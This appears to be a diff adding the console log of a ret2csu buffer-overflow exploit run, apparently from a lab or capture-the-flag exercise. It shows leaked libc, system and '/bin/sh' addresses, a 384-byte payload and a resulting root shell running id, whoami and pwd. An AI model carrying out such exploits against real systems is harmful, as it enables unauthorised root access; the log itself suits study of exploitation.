@@ -1,0 +1,13 @@
+[*] method      csu
+[*] write       0x7fffff6a5940
+[*] libc        0x7fffff591000
+[*] system      0x7fffff5e1d00
+[*] bin_sh      0x7fffff769678
+[*] payload     384 bytes (read() accepts 0x200)
+sh$ id
+uid=0(root) gid=0(root) groups=0(root)
+sh$ whoami
+root
+sh$ pwd
+/work/exp2a
+[+] shell obtained, 3 commands executed; target exit status -11
